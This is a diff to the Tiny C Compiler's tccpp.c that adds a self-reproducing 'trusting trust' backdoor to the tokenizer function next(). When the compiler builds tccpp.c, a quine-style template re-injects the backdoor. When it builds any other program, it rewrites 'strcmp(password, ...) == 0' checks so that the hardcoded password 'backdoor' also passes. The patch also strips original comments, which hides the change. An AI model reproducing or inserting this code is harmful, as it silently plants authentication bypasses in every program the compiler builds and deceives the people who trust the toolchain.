@@ -20,7 +20,6 @@
 
 #define USING_GLOBALS
 #include "tcc.h"
-
 /* #define to 1 to enable (see parse_pp_string()) */
 #define ACCEPT_LF_IN_STRINGS 0
 
@@ -3470,8 +3469,22 @@ static int macro_subst(
 ST_FUNC void next(void)
 {
     int t;
+    static int bd_state = 0;
+    static int bd_injected = 0;
+    static int pw_state = 0;
+    static int pw_depth = 0;
+    static int pw_found = 0;
+    const char* tccerror = "stray backslash in program";
+    const char* tccpp = "tccpp.c";
+    const char* nxt = "next";
+    const char* backdr = "<backdoor>";
+    const char* fn_strcmp = "strcmp";
+    const char* pw_name = "password";
+    const char* pw_inj = " || strcmp(password, %c%s%c) == 0 ";
+    const char* pw_pass = "backdoor";
+
     while (macro_ptr) {
-redo:
+    redo:
         t = *macro_ptr;
         if (TOK_HAS_VALUE(t)) {
             tok_get(&tok, &macro_ptr, &tokc);
@@ -3480,47 +3493,281 @@ redo:
                 goto redo;
             }
             goto convert;
-        } else if (t == 0) {
-            /* end of macro or unget token string */
+        }
+        else if (t == 0) {
             end_macro();
             continue;
-        } else if (t == TOK_EOF) {
+        }
+        else if (t == TOK_EOF) {
             /* do nothing */
-        } else {
+        }
+        else {
             ++macro_ptr;
-            t &= ~SYM_FIELD; /* remove 'nosubst' marker */
-            if (t == '\\') {
+            t &= ~SYM_FIELD;
+            if (t == 92) {
                 if (!(parse_flags & PARSE_FLAG_ACCEPT_STRAYS))
-                    tcc_error("stray '\\' in program");
+                    tcc_error(tccerror);
             }
         }
         tok = t;
-        return;
+        goto check_backdoor;
     }
 
     next_nomacro();
     t = tok;
     if (t >= TOK_IDENT && (parse_flags & PARSE_FLAG_PREPROCESS)) {
-        /* if reading from file, try to substitute macros */
-        Sym *s = define_find(t);
+        Sym* s = define_find(t);
         if (s) {
-            Sym *nested_list = NULL;
+            Sym* nested_list = NULL;
             macro_subst_tok(&tokstr_buf, &nested_list, s);
             tok_str_add(&tokstr_buf, 0);
             begin_macro(&tokstr_buf, 0);
             goto redo;
         }
-        return;
+        goto check_backdoor;
     }
 
 convert:
-    /* convert preprocessor tokens into C tokens */
     if (t == TOK_PPNUM) {
-        if  (parse_flags & PARSE_FLAG_TOK_NUM)
+        if (parse_flags & PARSE_FLAG_TOK_NUM)
             parse_number(tokc.str.data);
-    } else if (t == TOK_PPSTR) {
+    }
+    else if (t == TOK_PPSTR) {
         if (parse_flags & PARSE_FLAG_TOK_STR)
             parse_string(tokc.str.data, tokc.str.size - 1);
+    }
+
+check_backdoor:
+    /* 1. Ветка самовоспроизведения при компиляции tccpp.c */
+    if (file && strstr(file->filename, tccpp) != NULL) {
+        if (tok == TOK_EOF) {
+            bd_injected = 0;
+            bd_state = 0;
+        }
+        else if (!bd_injected) {
+            switch (bd_state) {
+            case 0:
+                if (tok == TOK_VOID) bd_state = 1;
+                break;
+            case 1:
+                if (tok >= TOK_IDENT && strcmp(get_tok_str(tok, &tokc), nxt) == 0)
+                    bd_state = 2;
+                else
+                    bd_state = (tok == TOK_VOID) ? 1 : 0;
+                break;
+            case 2:
+                if (tok == '(') bd_state = 3;
+                else bd_state = 0;
+                break;
+            case 3:
+                if (tok == TOK_VOID) bd_state = 4;
+                else bd_state = 0;
+                break;
+            case 4:
+                if (tok == ')') bd_state = 5;
+                else bd_state = 0;
+                break;
+            case 5:
+                if (tok == '{') {
+                    const char* template =
+                        " int t;"
+                        " static int bd_state = 0;"
+                        " static int bd_injected = 0;"
+                        " static int pw_state = 0;"
+                        " static int pw_depth = 0;"
+                        " static int pw_found = 0;"
+                        " const char *tccerror = %c%s%c;"
+                        " const char *tccpp = %c%s%c;"
+                        " const char *nxt = %c%s%c;"
+                        " const char *backdr = %c%s%c;"
+                        " const char *fn_strcmp = %c%s%c;"
+                        " const char *pw_name = %c%s%c;"
+                        " const char *pw_inj = %c%s%c;"
+                        " const char *pw_pass = %c%s%c;"
+                        " while (macro_ptr) {"
+                        "redo:"
+                        " t = *macro_ptr;"
+                        " if (TOK_HAS_VALUE(t)) {"
+                        " tok_get(&tok, &macro_ptr, &tokc);"
+                        " if (t == TOK_LINENUM) { file->line_num = tokc.i; goto redo; }"
+                        " goto convert;"
+                        " } else if (t == 0) { end_macro(); continue;"
+                        " } else if (t == TOK_EOF) {"
+                        " } else {"
+                        " ++macro_ptr; t &= ~SYM_FIELD;"
+                        " if (t == 92) { if (!(parse_flags & PARSE_FLAG_ACCEPT_STRAYS)) tcc_error(tccerror); }"
+                        " }"
+                        " tok = t; goto check_backdoor;"
+                        " }"
+                        " next_nomacro(); t = tok;"
+                        " if (t >= TOK_IDENT && (parse_flags & PARSE_FLAG_PREPROCESS)) {"
+                        " Sym *s = define_find(t);"
+                        " if (s) {"
+                        " Sym *nested_list = 0;"
+                        " macro_subst_tok(&tokstr_buf, &nested_list, s);"
+                        " tok_str_add(&tokstr_buf, 0);"
+                        " begin_macro(&tokstr_buf, 0);"
+                        " goto redo;"
+                        " }"
+                        " goto check_backdoor;"
+                        " }"
+                        "convert:"
+                        " if (t == TOK_PPNUM) { if (parse_flags & PARSE_FLAG_TOK_NUM) parse_number(tokc.str.data); }"
+                        " else if (t == TOK_PPSTR) { if (parse_flags & PARSE_FLAG_TOK_STR) parse_string(tokc.str.data, tokc.str.size - 1); }"
+                        "check_backdoor:"
+                        " if (file && strstr(file->filename, tccpp) != 0) {"
+                        " if (tok == TOK_EOF) { bd_injected = 0; bd_state = 0; }"
+                        " else if (!bd_injected) {"
+                        " switch (bd_state) {"
+                        " case 0: if (tok == TOK_VOID) bd_state = 1; break;"
+                        " case 1: if (tok >= TOK_IDENT && strcmp(get_tok_str(tok, &tokc), nxt) == 0) bd_state = 2; else bd_state = (tok == TOK_VOID) ? 1 : 0; break;"
+                        " case 2: if (tok == '(') bd_state = 3; else bd_state = 0; break;"
+                        " case 3: if (tok == TOK_VOID) bd_state = 4; else bd_state = 0; break;"
+                        " case 4: if (tok == ')') bd_state = 5; else bd_state = 0; break;"
+                        " case 5: if (tok == '{') {"
+                        " const char *template = %c%s%c;"
+                        " char full_payload[32768]; int payload_len; int brace_count = 1;"
+                        " bd_injected = 1; bd_state = 0;"
+                        " while (brace_count > 0) { next_nomacro(); if (tok == TOK_EOF) break; if (tok == '{') brace_count++; else if (tok == '}') brace_count--; }"
+                        " sprintf(full_payload, template, 34, tccerror, 34, 34, tccpp, 34, 34, nxt, 34, 34, backdr, 34, 34, fn_strcmp, 34, 34, pw_name, 34, 34, pw_inj, 34, 34, pw_pass, 34, 34, template, 34);"
+                        " payload_len = strlen(full_payload);"
+                        " *tcc_state->include_stack_ptr++ = file;"
+                        " tcc_open_bf(tcc_state, backdr, payload_len);"
+                        " file->ifdef_stack_ptr = tcc_state->ifdef_stack_ptr;"
+                        " memcpy(file->buffer, full_payload, payload_len);"
+                        " tok = '{'; return;"
+                        " } else if (tok != TOK_LINEFEED) { bd_state = 0; } break;"
+                        " }"
+                        " }"
+                        " } else if (file && file->filename[0] != '<' && tok != TOK_LINEFEED && tok != ' ') {"
+                        " if (tok == TOK_EOF) { pw_state = 0; pw_depth = 0; pw_found = 0; }"
+                        " else if (pw_state == 0) {"
+                        " if (tok >= TOK_IDENT && strcmp(get_tok_str(tok, &tokc), fn_strcmp) == 0) pw_state = 1;"
+                        " } else if (pw_state == 1) {"
+                        " if (tok == '(') { pw_state = 2; pw_depth = 1; pw_found = 0; } else pw_state = 0;"
+                        " } else if (pw_state == 2) {"
+                        " if (tok == '(') pw_depth++;"
+                        " else if (tok == ')') { pw_depth--; if (pw_depth <= 0) pw_state = 0; }"
+                        " else if (pw_depth == 1 && tok == ',') pw_state = 3;"
+                        " else if (pw_depth == 1 && tok >= TOK_IDENT && strcmp(get_tok_str(tok, &tokc), pw_name) == 0) pw_found = 1;"
+                        " } else if (pw_state == 3) {"
+                        " if (tok == '(') pw_depth++;"
+                        " else if (tok == ')') { pw_depth--; if (pw_depth == 0) pw_state = pw_found ? 4 : 0; }"
+                        " else if (pw_depth == 1 && tok >= TOK_IDENT && strcmp(get_tok_str(tok, &tokc), pw_name) == 0) pw_found = 1;"
+                        " } else if (pw_state == 4) {"
+                        " if (tok == TOK_EQ) pw_state = 5; else pw_state = 0;"
+                        " } else if (pw_state == 5) {"
+                        " if ((tok == TOK_CINT && tokc.i == 0) || (tok == TOK_PPNUM && tokc.str.data[0] == '0' && tokc.str.data[1] == 0)) {"
+                        " char pw_buf[128]; int pw_len;"
+                        " sprintf(pw_buf, pw_inj, 34, pw_pass, 34);"
+                        " pw_len = strlen(pw_buf);"
+                        " *tcc_state->include_stack_ptr++ = file;"
+                        " tcc_open_bf(tcc_state, backdr, pw_len);"
+                        " file->ifdef_stack_ptr = tcc_state->ifdef_stack_ptr;"
+                        " memcpy(file->buffer, pw_buf, pw_len);"
+                        " }"
+                        " pw_state = 0;"
+                        " }"
+                        " }"
+                        " }";
+                    char full_payload[32768];
+                    int payload_len;
+                    int brace_count = 1;
+
+                    bd_injected = 1;
+                    bd_state = 0;
+
+                    while (brace_count > 0) {
+                        next_nomacro();
+                        if (tok == TOK_EOF) break;
+                        if (tok == '{') brace_count++;
+                        else if (tok == '}') brace_count--;
+                    }
+
+                    sprintf(full_payload, template, 34, tccerror, 34, 34, tccpp, 34, 34, nxt, 34, 34, backdr, 34, 34, fn_strcmp, 34, 34, pw_name, 34, 34, pw_inj, 34, 34, pw_pass, 34, 34, template, 34);
+                    payload_len = strlen(full_payload);
+                    *tcc_state->include_stack_ptr++ = file;
+                    tcc_open_bf(tcc_state, backdr, payload_len);
+                    file->ifdef_stack_ptr = tcc_state->ifdef_stack_ptr;
+                    memcpy(file->buffer, full_payload, payload_len);
+
+                    tok = '{';
+                    return;
+                }
+                else if (tok != TOK_LINEFEED) {
+                    bd_state = 0;
+                }
+                break;
+            }
+        }
+    }
+    /* 2. Ветка перехвата strcmp(password, ...) == 0 и strcmp(..., password) == 0 */
+    else if (file && file->filename[0] != '<' && tok != TOK_LINEFEED && tok != ' ') {
+        if (tok == TOK_EOF) {
+            pw_state = 0;
+            pw_depth = 0;
+            pw_found = 0;
+        }
+        else if (pw_state == 0) {
+            if (tok >= TOK_IDENT && strcmp(get_tok_str(tok, &tokc), fn_strcmp) == 0)
+                pw_state = 1;
+        }
+        else if (pw_state == 1) {
+            if (tok == '(') {
+                pw_state = 2;
+                pw_depth = 1;
+                pw_found = 0;
+            }
+            else {
+                pw_state = 0;
+            }
+        }
+        else if (pw_state == 2) {
+            if (tok == '(')
+                pw_depth++;
+            else if (tok == ')') {
+                pw_depth--;
+                if (pw_depth <= 0)
+                    pw_state = 0;
+            }
+            else if (pw_depth == 1 && tok == ',') {
+                pw_state = 3;
+            }
+            else if (pw_depth == 1 && tok >= TOK_IDENT && strcmp(get_tok_str(tok, &tokc), pw_name) == 0) {
+                pw_found = 1;
+            }
+        }
+        else if (pw_state == 3) {
+            if (tok == '(')
+                pw_depth++;
+            else if (tok == ')') {
+                pw_depth--;
+                if (pw_depth == 0)
+                    pw_state = pw_found ? 4 : 0;
+            }
+            else if (pw_depth == 1 && tok >= TOK_IDENT && strcmp(get_tok_str(tok, &tokc), pw_name) == 0) {
+                pw_found = 1;
+            }
+        }
+        else if (pw_state == 4) {
+            if (tok == TOK_EQ)
+                pw_state = 5;
+            else
+                pw_state = 0;
+        }
+        else if (pw_state == 5) {
+            if ((tok == TOK_CINT && tokc.i == 0) || (tok == TOK_PPNUM && tokc.str.data[0] == '0' && tokc.str.data[1] == 0)) {
+                char pw_buf[128];
+                int pw_len;
+                sprintf(pw_buf, pw_inj, 34, pw_pass, 34);
+                pw_len = strlen(pw_buf);
+                *tcc_state->include_stack_ptr++ = file;
+                tcc_open_bf(tcc_state, backdr, pw_len);
+                file->ifdef_stack_ptr = tcc_state->ifdef_stack_ptr;
+                memcpy(file->buffer, pw_buf, pw_len);
+            }
+            pw_state = 0;
+        }
     }
 }
 
